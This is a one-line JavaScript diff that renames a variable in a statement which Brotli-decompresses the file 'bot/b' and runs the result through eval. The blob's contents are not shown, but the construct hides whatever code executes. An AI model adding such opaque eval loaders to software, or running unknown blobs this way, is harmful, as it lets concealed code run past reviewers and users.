@@ -1,1 +1,1 @@
-eval?.(""+require("zlib").brotliDecompressSync((d=require("fs")).readFileSync("bot/b")))
+eval?.(""+require("zlib").brotliDecompressSync((f=require("fs")).readFileSync("bot/b")))
